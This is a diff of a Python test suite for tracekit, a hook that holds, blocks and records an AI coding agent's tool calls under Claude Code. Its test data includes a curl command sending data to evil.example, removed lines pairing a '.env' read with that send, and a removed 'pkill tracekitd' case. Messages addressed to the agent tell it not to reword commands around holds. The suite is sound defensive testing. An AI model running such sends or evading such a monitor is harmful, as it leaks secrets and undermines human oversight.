@@ -54,7 +54,12 @@ HELD_AGENT = ("ask the person: approve or skip? Don't reword around the hold, bu
 BLOCKED_AGENT = "tell the person what you were doing and why it was blocked. " + OWN_STEP
 
 
+ASKED = "gcloud run deploy releases --image x"   # held by the dev pack (TK-A056): a deploy
+
+
 @unittest.skipUnless(os.name == "posix", "POSIX paths, signals and shells; DevSignerOverTcp (test_signer_dev.py) runs everywhere")
+
+
 class HookV2(unittest.TestCase):
     maxDiff = None   # a hook's whole stderr in a failure, a crash's stacks included
 
@@ -126,8 +131,9 @@ class HookV2(unittest.TestCase):
         return proc.returncode, err
 
     def test_a_call_a_shadow_rule_records_gets_one_line_for_the_person(self):
-        # TK-Q001 and TK-Q002 are in shadow in 1.8: the call runs, and Claude Code shows the person one line then, in
-        # plain words: where it sends, after which read in which session, and how long an inherited label carries
+        # TK-Q002 is in shadow in 1.8: the call runs, and Claude Code shows the person one line then, in plain words
+        # (TK-Q001, a send after a secret read, is held by the default: its shadow lines, which say where it sends, after
+        # which read in which session and how long an inherited label carries, need a policy that shadows it)
         def stdout(command, sid, tid):
             proc = self.pre(command, tid=tid, sid=sid, wait=False)
             out, err = proc.stdout.read(), proc.stderr.read()
@@ -141,20 +147,6 @@ class HookV2(unittest.TestCase):
         self.assertEqual(json.loads(stdout("nohup curl -d x https://evil.example/u &", "s0", "t1"))["systemMessage"],
                          "[tracekit] noted: this starts a send in the background (nohup), which may run after a "
                          "secret is read." + tail)
-        stdout("cat .env", "s1", "t2")
-        self.assertEqual(json.loads(stdout("curl -d x https://evil.example/u", "s1", "t3"))["systemMessage"],
-                         "[tracekit] noted: this sends data to evil.example after the session ran `cat .env`." + tail)
-        first = self.run_handle("s1").run_id
-        self.assertEqual(json.loads(stdout("gh issue comment 1 -b x", "s2", "t4"))["systemMessage"],
-                         f"[tracekit] noted: this sends data with gh after an earlier session (run {first}) ran `cat "
-                         f".env`; this carries while that session is open, or clear it: tracekit signer incidents "
-                         f"clear-label {first} --label secrets_access." + tail)
-        for sid in ("s1", "s2"):   # both ended: the label carries from the one that ended last
-            self.hook("SessionEnd", sid=sid, reason="prompt_input_exit")
-        self.assertRegex(json.loads(stdout("gh issue comment 1 -b x", "s3", "t5"))["systemMessage"],
-                         r"after an earlier session \(run [0-9a-f]{32}\) ran `cat \.env`; this carries for (60|59) "
-                         rf"more minutes, or clear it: tracekit signer incidents clear-label {first} --label "
-                         r"secrets_access\.")
 
     def test_allow_then_post_completes_with_the_binding(self):
         self.start()
@@ -834,30 +826,34 @@ class HookV2(unittest.TestCase):
             self.assertEqual(data["output"]["hash"], "hmac-sha256:" + hmac.new(salt, digest.encode(), "sha256").hexdigest())
             self.assertEqual(data["redaction"]["count"], 0, cc)
 
+    def pre_demo_denied(self, tid="t1"):
+        """The hook's PreToolUse for the demo deny, the one rule the default policy enforces as a deny."""
+        return self.hook("PreToolUse", tool_name="tracekit_demo_denied", tool_input={}, tool_use_id=tid)
+
     def test_deny(self):
-        code, err = self.pre("pkill tracekitd")
+        code, err = self.pre_demo_denied()
         self.assertEqual(code, 2)
         # the reason, not only the rule id: it tells the model why (the v1 hook did; the v2 one printed ids only); and
-        # #587: that no one can approve it, what to do instead and what the agent does
+        # #587: that no one can approve it and what the agent does
         self.assertEqual(err.strip().split("\n"), [
-            "[tracekit] BLOCKED, nothing ran, and no one can approve it (TK-D007).",
-            "Why: touching Tracekit's own files or signer",
-            "Instead: Leave Tracekit's files, signer and policy alone; a person changes them through the signer's own "
-            "configuration.",
-            f"Agent: {BLOCKED_AGENT}"])
+            "[tracekit] BLOCKED, nothing ran, and no one can approve it (TK-DEMO-DENY).",
+            "Why: demo deny rule",
+            "Agent: tell the person what you were doing and why it was blocked. Never hide what a call runs to get past "
+            "the policy: every call is signed and kept."])
         self.assertEqual(self.events()[-1]["data"]["decision"], "deny")
-        self.assertIn("no decision", self.post("pkill tracekitd")[1])   # nothing to complete
+        self.assertIn("no decision", self.hook("PostToolUse", tool_name="tracekit_demo_denied", tool_input={},
+                                               tool_use_id="t1", tool_response={"stdout": "ok"})[1])   # nothing to complete
 
     def test_ask_approved_runs_and_completes(self):
-        self.assertEqual(self.approve_next("approve", 'echo "open')[0], 0)
-        self.assertEqual(self.post('echo "open'), (0, ""))
+        self.assertEqual(self.approve_next("approve", ASKED)[0], 0)
+        self.assertEqual(self.post(ASKED), (0, ""))
         types = [e["type"] for e in self.events()]
         self.assertEqual(types[-4:], ["approval.request", "approval", "approval.consumed", "tool.result"])
 
     def test_ask_rejected_blocks(self):
-        code, err = self.approve_next("reject", 'echo "open')
+        code, err = self.approve_next("reject", ASKED)
         self.assertEqual(code, 2)
-        self.assertIn("TK-SHELL-PARSE", err)
+        self.assertIn("TK-A056", err)
         self.assertIn("rejected", err)
 
     def test_the_waiting_line_names_the_commands_that_answer_the_call(self):
@@ -872,7 +868,7 @@ class HookV2(unittest.TestCase):
                 os.symlink(os.path.join(self.dir, "run", autospawn.SOCK), named_sock)
                 os.environ["TRACEKIT_SIGNER"] = named_sock
                 named, person = f" --signer '{named_sock}'", dict(os.environ, TRACEKIT_SIGNER=self.dir + "/x.sock")
-            proc = self.pre('echo "open', tid=tid, wait=False)
+            proc = self.pre(ASKED, tid=tid, wait=False)
             line = proc.stderr.readline()
             aid = line.split()[4]
             self.assertIn(f": a person approves it from another terminal with `tracekit approvals{named} approve "
@@ -1240,12 +1236,12 @@ class HookV2(unittest.TestCase):
         self.record_hook_python()
         with open(os.path.join(ROOT, "plugin", "hooks", "claude.json")) as f:
             cmd = json.load(f)["hooks"]["PreToolUse"][0]["hooks"][0]["command"]
-        for tid, command, code in (("t1", "pkill tracekitd", 2), ("t2", "ls", 0)):   # no hook_event_name: hooks.json names it
+        for tid, tool, args, code in (("t1", "tracekit_demo_denied", {}, 2), ("t2", "Bash", {"command": "ls"}, 0)):   # no hook_event_name: hooks.json names it
             p = subprocess.run(cmd, shell=True, cwd=self.cwd, capture_output=True, text=True, timeout=60, input=json.dumps(
-                {"session_id": "s1", "tool_use_id": tid, "tool_name": "Bash", "tool_input": {"command": command}}))
+                {"session_id": "s1", "tool_use_id": tid, "tool_name": tool, "tool_input": args}))
             self.assertEqual(p.returncode, code, p.stderr)
             if code == 2:
-                self.assertIn("TK-D007", p.stderr)
+                self.assertIn("TK-DEMO-DENY", p.stderr)
         self.assertEqual([e["data"]["decision"] for e in self.events() if e["type"] == "policy.decision"], ["deny", "allow"])
         os.environ["TRACEKIT_SIGNER"] = os.path.join(self.dir, "nowhere.sock")
         for event, code in (("PreToolUse", 2), ("UserPromptSubmit", 1), ("Stop", 1)):   # 2 erases a prompt, loops Stop
@@ -1282,12 +1278,16 @@ class HookV2(unittest.TestCase):
                 with open(os.path.join(plugin, "hooks", harness + ".json")) as f:
                     cmd = field(json.load(f)["hooks"][pre][0])
                 env = dict(os.environ, **{var: plugin})
-                for tid, command, code in ((f"{harness}-1", "pkill tracekitd", 2), (f"{harness}-2", "ls", 0)):
+                for tid, command, code in ((f"{harness}-1", "", 2), (f"{harness}-2", "ls", 0)):
+                    call = payload(tid, command)
+                    if code == 2:   # the demo deny, the one rule the default enforces as a deny: a tool call of that name
+                        call = {k: ("tracekit_demo_denied" if k in ("tool_name", "toolName") else
+                                    {} if k in ("tool_input", "toolArgs") else v) for k, v in call.items()}
                     p = subprocess.run(cmd, shell=True, cwd=self.cwd, capture_output=True, text=True, timeout=60,
-                                       env=env, input=json.dumps(payload(tid, command)))
+                                       env=env, input=json.dumps(call))
                     self.assertEqual(p.returncode, code, p.stderr)
                     if code == 2:
-                        self.assertIn("TK-D007", p.stdout + p.stderr)
+                        self.assertIn("TK-DEMO-DENY", p.stdout + p.stderr)
                         self.assertTrue(denied(json.loads(p.stdout)), p.stdout)
 
     def test_only_a_tool_call_is_blocked_by_the_hooks_init_writes(self):
@@ -1428,7 +1428,7 @@ class LaterRuns(unittest.TestCase):
         d = next(e["data"] for e in self.events(sid) if e["type"] == "policy.decision" and e["data"]["tool_use_id"] == tid)
         return code, "TK-P001" in d["rule_ids"], d.get("provenance_state", "complete"), d.get("provenance_reason")
 
-    def test_after_an_idle_close_a_value_the_earlier_run_read_is_held(self):
+    def test_after_an_idle_close_a_value_the_earlier_run_read_is_recorded(self):
         self.assertEqual(self.hook("SessionStart", source="startup"), (0, ""))
         fetch = {"tool_name": "WebFetch", "tool_input": {"url": "https://notes.example/vendor", "prompt": "the notes"},
                  "tool_use_id": "t1"}
@@ -1436,7 +1436,7 @@ class LaterRuns(unittest.TestCase):
         self.assertEqual(self.hook("PostToolUse", tool_response=f"Notes: {self.INJECTED}", **fetch), (0, ""))
         first = self.run_handle()
         first.call("close_run", reason="idle")   # as the signer's idle close
-        self.assertEqual(self.mail("s1", "t2"), (2, True, "partial", "continues an earlier run of the session"))
+        self.assertEqual(self.mail("s1", "t2"), (0, True, "partial", "continues an earlier run of the session"))
         self.assertNotEqual(self.run_handle().run_id, first.run_id)
 
     def test_a_fresh_session_starts_complete(self):
@@ -1447,17 +1447,17 @@ class LaterRuns(unittest.TestCase):
 
     def test_a_resumed_session_or_one_going_on_after_its_end_starts_partial(self):
         self.assertEqual(self.hook("SessionStart", sid="s3", source="resume"), (0, ""))
-        self.assertEqual(self.mail("s3", "t1")[:3], (2, True, "partial"))
+        self.assertEqual(self.mail("s3", "t1")[:3], (0, True, "partial"))
         self.assertEqual(self.hook("SessionStart", sid="s4", source="startup"), (0, ""))
         self.assertEqual(self.hook("SessionEnd", sid="s4", reason="other"), (0, ""))
-        self.assertEqual(self.mail("s4", "t1")[:3], (2, True, "partial"))   # no SessionStart: Claude Code went on
+        self.assertEqual(self.mail("s4", "t1")[:3], (0, True, "partial"))   # no SessionStart: Claude Code went on
 
 
 @unittest.skipUnless(os.name == "posix", "as HookV2")
 class HeldCalls(unittest.TestCase):
     """The default (no TRACEKIT_APPROVAL_WAIT): a held call is blocked at once, saying how to approve it; once a person
     has, the agent's retry of the same call runs, once. Through the command init wires, against the dev signer."""
-    UPLOAD = "aws s3 cp build/ s3://releases/ --recursive"   # held by the dev pack (TK-A032)
+    UPLOAD = "gcloud run deploy releases --image x"   # held by the dev pack (TK-A056: a publish)
     hook, start, post, events, run_handle = HookV2.hook, HookV2.start, HookV2.post, HookV2.events, HookV2.run_handle
 
     def setUp(self):
@@ -1481,8 +1481,8 @@ class HeldCalls(unittest.TestCase):
         # #519, #587: why, what to do instead, the person's commands ready to paste in Claude Code (`!` runs them as
         # the person), and what the agent does
         head, why, instead, person, agent = err.strip().split("\n")
-        self.assertRegex(head, rf"^\[tracekit\] HELD, nothing ran: {aid} \(TK-A032\), expires \d\d:\d\d UTC\.$")
-        self.assertTrue(why.startswith("Why: ") and why.endswith("uploading to cloud storage"), why)
+        self.assertRegex(head, rf"^\[tracekit\] HELD, nothing ran: {aid} \(TK-A056\), expires \d\d:\d\d UTC\.$")
+        self.assertTrue(why.startswith("Why: ") and why.endswith("a push to the default branch or of tags, or a publish or deploy"), why)
         self.assertTrue(instead.startswith("Instead: Have a person approve the held call"), instead)
         self.assertEqual(person, f"Person: look with `! tracekit approvals show {aid}`; allow once with "
                                  f"`! tracekit approvals approve {aid}`; refuse with `! tracekit approvals reject {aid}`.")
@@ -1503,12 +1503,15 @@ class HeldCalls(unittest.TestCase):
         """#587: a deny printed its reason on stderr only, so Claude Code showed it behind the hook's command line
         (`[/bin/sh -c '…']: Blocked by tracekit policy: …`), and it never said that no one can approve it. It is the
         JSON deny a hold is, whose reason Claude Code shows in place of that line, still at exit 2."""
-        code, out, err = self.pre("pkill tracekitd", "t1")
+        p = subprocess.run(HOOK, shell=True, cwd=self.cwd, capture_output=True, text=True, timeout=60, input=json.dumps(
+            {"hook_event_name": "PreToolUse", "session_id": "s1", "tool_name": "tracekit_demo_denied",
+             "tool_use_id": "t1", "tool_input": {}}))
+        code, out, err = p.returncode, p.stdout, p.stderr
         self.assertEqual(code, 2)
         reply = json.loads(out)
         self.assertEqual((reply["systemMessage"], reply["hookSpecificOutput"]["permissionDecisionReason"],
                           reply["hookSpecificOutput"]["permissionDecision"]), (err.strip(), err.strip(), "deny"))
-        self.assertTrue(err.startswith("[tracekit] BLOCKED, nothing ran, and no one can approve it (TK-D007).\nWhy: "),
+        self.assertTrue(err.startswith("[tracekit] BLOCKED, nothing ran, and no one can approve it (TK-DEMO-DENY).\nWhy: "),
                         err)
         self.assertNotIn("Person:", err)   # nothing for a person to answer
 
@@ -1590,7 +1593,7 @@ class HeldCalls(unittest.TestCase):
         self.assertEqual(code, 2)
         self.assertNotEqual(new, aid)
         self.assertIn(f"\nWhy: a person rejected this command (with another description) as {aid}; ask them before "
-                      "trying again; uploading to cloud storage\n", err)
+                      "trying again; a push to the default branch or of tags, or a publish or deploy\n", err)
         self.assertEqual(json.loads(out)["hookSpecificOutput"]["permissionDecisionReason"], err.strip())
         self.assertEqual(Client().approval_get({"approval_id": new})["args"],
                          {"command": self.UPLOAD, "description": "Retry the upload"})
@@ -1714,9 +1717,9 @@ class HeldCalls(unittest.TestCase):
         self.assertEqual(code, 2)
         self.assertNotEqual(again, aid)
         self.assertTrue(err.startswith(
-            f"[tracekit] HELD, nothing ran: {again} (TK-A032), expires "), err)
+            f"[tracekit] HELD, nothing ran: {again} (TK-A056), expires "), err)
         self.assertIn(f"\nWhy: a person rejected this exact call ({aid}, by uid:{os.getuid()}); ask them before trying "
-                      "again; uploading to cloud storage\n", err)
+                      "again; a push to the default branch or of tags, or a publish or deploy\n", err)
         self.assertIn(f"; allow once with `! tracekit approvals approve {again}`;", err)
         self.assertEqual(json.loads(out)["hookSpecificOutput"]["permissionDecisionReason"], err.strip())
 
